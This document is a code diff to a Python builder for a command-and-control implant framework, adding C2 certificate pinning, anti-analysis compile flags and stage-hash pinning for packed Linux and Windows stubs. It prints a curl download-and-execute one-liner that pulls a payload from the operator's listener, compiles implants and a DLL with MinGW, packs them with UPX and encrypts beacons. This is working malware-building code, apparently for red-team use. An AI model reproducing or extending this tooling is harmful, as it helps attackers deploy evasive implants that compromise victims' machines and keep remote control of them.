@@ -7,6 +7,7 @@ into a testable, profile-driven builder.
 from __future__ import annotations
 
 import base64
+import hashlib
 import json
 import os
 import re
@@ -160,6 +161,61 @@ def _preflight(profile: C2Profile) -> bool:
         print_error(f"Missing required tools for {profile.name}: {', '.join(missing)}")
         return False
     return True
+
+
+def _c2_cert_spki_pin() -> str:
+    """Return the SHA-256 SPKI pin of the C2 leaf certificate.
+
+    Args:
+        None.
+
+    Returns:
+        Lowercase hex digest, or "" when cert.pem is absent/unreadable
+        (implant then skips pinning, lab TOFU behaviour).
+    """
+    try:
+        from cryptography import x509
+        from cryptography.hazmat.primitives import serialization
+
+        cert = x509.load_pem_x509_certificate(Path("cert.pem").read_bytes())
+        spki = cert.public_key().public_bytes(
+            encoding=serialization.Encoding.DER,
+            format=serialization.PublicFormat.SubjectPublicKeyInfo,
+        )
+        return hashlib.sha256(spki).hexdigest()
+    except Exception:
+        return ""
+
+
+def _lab_compile_flags() -> str:
+    """Return the compile-time lab knobs for stage binaries.
+
+    Engagement binaries carry no runtime escape hatch: the VM allow and the
+    permissive lab TLS profile are compile-time decisions read from
+    ``payload.json[anti_analysis]`` (``allow_vm_build``, ``lab_insecure_tls``).
+
+    Args:
+        None.
+
+    Returns:
+        Extra ``-D`` flags for the stage compiler.
+    """
+    try:
+        anti = (load_payload() or {}).get("anti_analysis", {}) or {}
+    except Exception:
+        anti = {}
+
+    def _truthy(value: object) -> bool:
+        if isinstance(value, bool):
+            return value
+        return str(value or "").strip().lower() in ("true", "yes", "on", "1")
+
+    flags = ""
+    if _truthy(anti.get("allow_vm_build", False)):
+        flags += "-DLZ_ALLOW_VM "
+    if _truthy(anti.get("lab_insecure_tls", False)):
+        flags += "-DLZ_LAB_INSECURE_TLS "
+    return flags
 
 
 def _render_template(content: str, context: dict[str, Any]) -> str:
@@ -726,6 +782,7 @@ chmod +x /tmp/stub && \
             "url_traffic_3": url_traffic_3,
             "listener": listener,
             "c2_fallback_urls": _go_string_list(_resolve_fallback_urls(self.params)),
+            "c2_cert_sha256": _c2_cert_spki_pin(),
         }
 
         def _read(path_: str) -> str:
@@ -854,12 +911,6 @@ chmod +x /tmp/stub && \
             curl_payload = f"curl -o payload.sh {curl_flags} {protocol}://{lhost}:{lport}/s/payload.sh ; chmod +x payload.sh ; ./payload.sh "
             print_msg(curl_payload)
 
-            with open("sessions/implant/stub_lin.c", "r") as f:
-                stub = f.read()
-            stub = _render_template(stub, {"lhost": stage_host, "lport": lport})
-            _write("sessions/stub.c", stub)
-            self.cmd("gcc -o sessions/stub sessions/stub.c -lcurl && upx sessions/stub")
-
         elif platform == "windows":
             compile_cw = f"x86_64-w64-mingw32-gcc -o sessions/b{line}.exe sessions/wmr.c -lws2_32 -lwininet"
             command_mrhyde = f"x86_64-w64-mingw32-gcc -shared -o {path}/sessions/mrhyde.dll {path}/sessions/mrhydew.c -lkernel32 -luser32 -ladvapi32"
@@ -871,13 +922,6 @@ chmod +x /tmp/stub && \
             print_msg(_win_fetch(implant_go))
             print_msg(_win_fetch(implant_go2))
             print_msg(_win_fetch(f"b{line}.exe"))
-            with open("sessions/implant/stub.c", "r") as f:
-                stub = f.read()
-            stub = _render_template(stub, {"lhost": stage_host, "lport": stage_port})
-            _write("sessions/stub.c", stub)
-            self.cmd(
-                "x86_64-w64-mingw32-gcc -o sessions/stub.exe sessions/stub.c -lwinhttp -ladvapi32 -s -Os -static -fno-stack-protector -lcrypt32 && upx sessions/stub.exe"
-            )
             self.cmd(compile_cw)
             self.cmd(command_mrhyde)
 
@@ -907,6 +951,33 @@ chmod +x /tmp/stub && \
             ).encode("utf-8")
             print_msg("New Camuflage File " + str(newname))
             shutil.copy(file, newname)
+
+        # --- Stub build (stage integrity pinned to the final binary bytes) ---
+        from modules.stub_template_sync import synchronize
+
+        synchronize()
+        stage_path = Path(self.sessions_dir) / binary
+        try:
+            stage_digest = hashlib.sha256(stage_path.read_bytes()).hexdigest()
+        except OSError:
+            stage_digest = ""
+        if platform == "linux":
+            with open("sessions/implant/stub_lin.c", "r") as f:
+                stub = f.read()
+            stub = _render_template(stub, {"lhost": stage_host, "lport": lport, "stage_sha256": stage_digest})
+            _write("sessions/stub.c", stub)
+            self.cmd("gcc -o sessions/stub sessions/stub.c -lcurl -lcrypto && upx sessions/stub")
+        elif platform == "windows":
+            with open("sessions/implant/stub.c", "r") as f:
+                stub = f.read()
+            stub = _render_template(stub, {"lhost": stage_host, "lport": stage_port, "stage_sha256": stage_digest})
+            _write("sessions/stub.c", stub)
+            lab_flags = _lab_compile_flags()
+            self.cmd(
+                "x86_64-w64-mingw32-gcc -o sessions/stub.exe sessions/stub.c -lwinhttp -ladvapi32 -s -Os -static -fno-stack-protector -lcrypt32 "
+                + lab_flags
+                + " && upx sessions/stub.exe"
+            )
 
         # --- Beacon encryption ---
         self.toastr(f"Encrypting beacon {binary}...", type="info")
